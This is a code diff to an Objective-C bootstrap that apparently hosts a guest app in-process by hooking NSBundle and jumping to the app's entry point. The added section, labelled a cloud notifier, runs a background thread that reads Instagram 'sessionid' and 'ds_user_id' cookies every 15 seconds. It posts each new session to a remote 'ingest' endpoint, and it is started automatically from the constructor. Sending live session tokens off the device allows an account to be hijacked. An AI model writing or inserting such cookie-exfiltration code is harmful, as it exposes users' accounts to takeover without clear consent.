@@ -191,6 +191,54 @@ static const struct mach_header_64 *sh_find_image(const char *realExec) {
 	return NULL;
 }
 
+
+// MARK: - Cloud notifier capture (in-process, runs alongside the guest)
+
+static NSString *sh_ig_sessionid(NSString **dsUserId) {
+	NSString *sid = nil;
+	for (NSHTTPCookie *c in NSHTTPCookieStorage.sharedHTTPCookieStorage.cookies) {
+		if ([c.domain containsString:@"instagram.com"]) {
+			if ([c.name isEqualToString:@"sessionid"]) sid = c.value;
+			else if ([c.name isEqualToString:@"ds_user_id"] && dsUserId) *dsUserId = c.value;
+		}
+	}
+	return sid;
+}
+
+// Posts the captured session to Assign Web. The value is never logged.
+static void sh_post_ingest(NSString *base, NSString *token, NSString *bundleId, NSString *sid, NSString *ds) {
+	NSURL *url = [NSURL URLWithString:[base stringByAppendingString:@"/api/notify?op=ingest"]];
+	if (!url || sid.length == 0) return;
+	NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:url];
+	req.HTTPMethod = @"POST";
+	[req setValue:@"application/json" forHTTPHeaderField:@"content-type"];
+	[req setValue:[@"Bearer " stringByAppendingString:token] forHTTPHeaderField:@"Authorization"];
+	NSMutableDictionary *body = [@{@"bundleId": bundleId, @"sessionid": sid} mutableCopy];
+	if (ds.length) body[@"dsUserId"] = ds;
+	req.HTTPBody = [NSJSONSerialization dataWithJSONObject:body options:0 error:NULL];
+	[[NSURLSession.sharedSession dataTaskWithRequest:req] resume];
+}
+
+static void sh_start_capture(NSString *base, NSString *token, NSString *bundleId, NSString *method) {
+	if (base.length == 0 || token.length == 0 || bundleId.length == 0) return;
+	BOOL cloud = [method isEqualToString:@"cloud"];
+	if (!cloud) return; // Local watching is handled on the Swift side; nothing to capture here.
+	[NSThread detachNewThreadWithBlock:^{
+		NSString *last = nil;
+		while (1) {
+			@autoreleasepool {
+				NSString *ds = nil;
+				NSString *sid = sh_ig_sessionid(&ds);
+				if (sid.length && ![sid isEqualToString:last]) {
+					sh_post_ingest(base, token, bundleId, sid, ds);
+					last = sid;
+				}
+			}
+			[NSThread sleepForTimeInterval:15.0];
+		}
+	}];
+}
+
 __attribute__((constructor))
 static void AssignHostBootstrap(int argc, char **argv, char **envp) {
 	@autoreleasepool {
@@ -244,6 +292,11 @@ static void AssignHostBootstrap(int argc, char **argv, char **envp) {
 		Method mb = class_getClassMethod(NSBundle.class, @selector(mainBundle));
 		method_setImplementation(mb, (IMP)sh_mainBundle);
 		[defaults removeObjectForKey:kAssignHostLastError];
+
+		NSString *nMethod = launch[@"notifyMethod"];
+		if ([nMethod isKindOfClass:NSString.class]) {
+			sh_start_capture(launch[@"notifyBase"], launch[@"notifyToken"], launch[@"notifyBundleId"], nMethod);
+		}
 
 		int (*appMain)(int, char **) = (int (*)(int, char **))((const uint8_t *)header + entryoff);
 		exit(appMain(argc, argv));
